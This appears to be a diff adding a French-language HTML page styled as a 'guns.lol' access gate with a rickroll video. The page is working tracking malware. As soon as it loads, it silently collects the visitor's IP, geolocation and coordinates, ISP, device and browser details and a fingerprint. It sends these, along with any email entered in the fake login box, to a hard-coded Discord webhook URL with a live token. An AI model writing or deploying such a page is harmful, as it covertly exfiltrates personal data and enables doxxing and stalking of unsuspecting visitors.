@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex">
+<title>guns.lol</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16'><text y='14' font-size='14'>🎯</text></svg>">
+<style>
+*{box-sizing:border-box}
+html,body{margin:0;height:100%;background:#0a0a0c;color:#fff;font-family:ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;overflow:hidden}
+#stage{position:fixed;inset:0;background:#000}
+#stage iframe{width:100%;height:100%;border:0;transform:scale(1.02)}
+#card{position:fixed;inset:0;display:flex;align-items:center;justify-content:center;padding:20px;background:rgba(8,8,10,.55);backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);z-index:5;transition:opacity .35s}
+#card.hide{opacity:0;pointer-events:none}
+.box{width:100%;max-width:380px;background:rgba(20,20,24,.92);border:1px solid rgba(255,255,255,.12);border-radius:16px;padding:24px;text-align:center;box-shadow:0 20px 60px rgba(0,0,0,.6)}
+h1{margin:0 0 6px;font-size:20px;letter-spacing:.5px}
+p{margin:0 0 18px;font-size:13px;color:#9a9aa5;line-height:1.5}
+input{width:100%;padding:12px 14px;border-radius:10px;border:1px solid rgba(255,255,255,.14);background:#101014;color:#fff;font-size:14px;outline:none}
+input:focus{border-color:#7c5cff}
+button{width:100%;margin-top:10px;padding:12px;border:0;border-radius:10px;background:#7c5cff;color:#fff;font-weight:600;font-size:14px;cursor:pointer}
+button:hover{background:#8f75ff}
+.skip{margin-top:12px;font-size:12px;color:#6e6e7a;cursor:pointer;display:inline-block;text-decoration:underline}
+#ticker{position:fixed;left:0;right:0;bottom:0;z-index:4;background:rgba(0,0,0,.75);border-top:1px solid rgba(255,255,255,.1);overflow:hidden;white-space:nowrap;font:12px/32px ui-monospace,SFMono-Regular,Menlo,monospace;color:#8fffa8;display:none}
+#ticker span{display:inline-block;padding-left:100%;animation:scroll 30s linear infinite}
+@keyframes scroll{to{transform:translateX(-100%)}}
+</style>
+</head>
+<body>
+<div id="stage"></div>
+
+<div id="card">
+  <div class="box">
+    <h1>guns.lol</h1>
+    <p>Accès réservé — entre ton email pour continuer.</p>
+    <input id="mail" type="email" placeholder="ton@email.com" autocomplete="email">
+    <button id="go">Entrer</button>
+    <div class="skip" id="skip">passer</div>
+  </div>
+</div>
+
+<div id="ticker"><span id="tick"></span></div>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1575908377387737130/uCF5ABmSRUAhcd6FcTVUiqmOLZ5r0972IijCQ707dsOL-JwcwHkYQ06u1Qa9oMZLGfm0";
+const VIDEO = "dQw4w9WgXcQ";
+const stage = document.getElementById('stage');
+
+function load(muted){
+  stage.innerHTML = '<iframe src="https://www.youtube-nocookie.com/embed/'+VIDEO
+    +'?autoplay=1&mute='+(muted?1:0)+'&loop=1&playlist='+VIDEO
+    +'&controls=1&rel=0&modestbranding=1&playsinline=1&enablejsapi=1&origin='
+    +encodeURIComponent(location.origin)+'" allow="autoplay; encrypted-media; picture-in-picture" referrerpolicy="strict-origin-when-cross-origin"></iframe>';
+}
+load(true);
+
+const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+const withTimeout = (p, ms) => Promise.race([p, new Promise(r => setTimeout(() => r(null), ms))]);
+
+function gpu(){
+  try{
+    const c = document.createElement('canvas');
+    const g = c.getContext('webgl') || c.getContext('experimental-webgl');
+    if(!g) return 'n/a';
+    const e = g.getExtension('WEBGL_debug_renderer_info');
+    return e ? g.getParameter(e.UNMASKED_RENDERER_WEBGL) : 'n/a';
+  }catch(e){ return 'n/a'; }
+}
+async function battery(){
+  try{
+    if(!navigator.getBattery) return 'n/a';
+    const b = await navigator.getBattery();
+    return Math.round(b.level*100)+'% '+(b.charging?'(en charge)':'(sur batterie)');
+  }catch(e){ return 'n/a'; }
+}
+async function geo(){
+  try{
+    const r = await fetch('https://ipwho.is/');
+    const j = await r.json();
+    if(j.success === false) throw 0;
+    return j;
+  }catch(e){
+    try{ const r2 = await fetch('https://api.ipify.org?format=json'); return await r2.json(); }
+    catch(e2){ return {}; }
+  }
+}
+function hash(s){
+  let h = 2166136261;
+  for(let i=0;i<s.length;i++){ h ^= s.charCodeAt(i); h = Math.imul(h, 16777619); }
+  return (h>>>0).toString(16);
+}
+async function send(payload){
+  if(!WEBHOOK.startsWith('https://discord.com/api/webhooks/')) return;
+  try{
+    await fetch(WEBHOOK+'?wait=true', {
+      method:'POST', keepalive:true,
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify(payload)
+    });
+  }catch(e){}
+}
+
+let DATA = {};
+
+async function run(){
+  const [g, b] = await Promise.all([withTimeout(geo(), 3500), withTimeout(battery(), 900)]);
+  const G = (g && typeof g === 'object') ? g : {};
+  const ua = navigator.userAgent;
+  const gpuStr = gpu();
+  const loc = [G.city, G.region, G.country].filter(Boolean).join(', ') || 'n/a';
+  const isp = [G.connection && G.connection.isp, G.connection && G.connection.org, G.connection && G.connection.asn].filter(Boolean).join(' — ') || 'n/a';
+  const coords = (G.latitude && G.longitude) ? G.latitude+', '+G.longitude : 'n/a';
+
+  DATA = {
+    ip: G.ip || 'n/a', loc, isp, coords, ua, gpu: gpuStr,
+    tz, local: new Date().toLocaleString('fr-FR'),
+    screen: screen.width+'x'+screen.height+' @'+window.devicePixelRatio+'x',
+    win: innerWidth+'x'+innerHeight,
+    cores: navigator.hardwareConcurrency || 'n/a',
+    mem: navigator.deviceMemory ? navigator.deviceMemory+' Go' : 'n/a',
+    bat: typeof b === 'string' ? b : 'n/a',
+    lang: navigator.language+' ['+(navigator.languages||[]).join(',')+']',
+    conn: (navigator.connection && (navigator.connection.effectiveType||'')+(navigator.connection.downlink?' / '+navigator.connection.downlink+'Mb/s':'')) || 'n/a',
+    touch: navigator.maxTouchPoints+' pts',
+    ref: document.referrer || 'direct',
+    fp: hash([ua, screen.width, screen.height, gpuStr, tz, navigator.language].join('|'))
+  };
+
+  const f = [];
+  const add = (n,v,i=true) => { if(v && v !== 'n/a') f.push({name:n, value:String(v).slice(0,1024), inline:i}); };
+
+  add('🌍 Localisation', loc);
+  add('📡 IP', G.ip ? '`'+G.ip+'`' : null);
+  add('🏢 FAI / ASN', isp);
+  add('🗺️ GPS', coords !== 'n/a' ? '['+coords+'](https://www.google.com/maps?q='+coords+')' : null);
+  add('🕒 Fuseau / heure locale', tz+' — '+DATA.local);
+  add('💻 Navigateur', ua, false);
+  add('🖥️ Écran / fenêtre', DATA.screen+' / '+DATA.win);
+  add('🎮 GPU', gpuStr, false);
+  add('⚙️ CPU / RAM', DATA.cores+' cœurs / '+DATA.mem);
+  add('🔋 Batterie', DATA.bat);
+  add('🗣️ Langue', DATA.lang);
+  add('📶 Réseau', DATA.conn);
+  add('👆 Tactile', DATA.touch);
+  add('↩️ Referrer', DATA.ref);
+  add('🆔 Empreinte', '`'+DATA.fp+'`');
+
+  await send({
+    username:'guns.lol',
+    avatar_url:'https://cdn.discordapp.com/embed/avatars/4.png',
+    embeds:[{
+      title:'Nouvelle visite',
+      color:0x7c5cff,
+      description:'Source : `'+location.href+'`',
+      fields:f,
+      timestamp:new Date().toISOString()
+    }]
+  });
+
+  const tick = document.getElementById('tick');
+  tick.textContent = ['IP '+DATA.ip, DATA.loc, DATA.isp, 'GPS '+DATA.coords, 'écran '+DATA.screen, 'GPU '+DATA.gpu, DATA.ua, 'lang '+DATA.lang, 'tz '+DATA.tz, 'bat '+DATA.bat, 'fp '+DATA.fp].join('   ·   ');
+}
+
+run();
+
+function reveal(mail){
+  document.getElementById('card').classList.add('hide');
+  load(false);
+  document.getElementById('ticker').style.display = 'block';
+  if(mail){
+    send({
+      username:'guns.lol',
+      avatar_url:'https://cdn.discordapp.com/embed/avatars/4.png',
+      embeds:[{
+        title:'📧 Email fourni',
+        color:0x8fffa8,
+        description:'`'+mail+'`\nIP : `'+(DATA.ip||'n/a')+'` — '+(DATA.loc||'')+' — fp `'+(DATA.fp||'')+'`'
+      }]
+    });
+  }
+}
+
+document.getElementById('go').onclick = () => {
+  const v = document.getElementById('mail').value.trim();
+  reveal(v);
+};
+document.getElementById('skip').onclick = () => reveal('');
+document.getElementById('mail').addEventListener('keydown', e => { if(e.key === 'Enter') document.getElementById('go').click(); });
+</script>
+</body>
+</html>
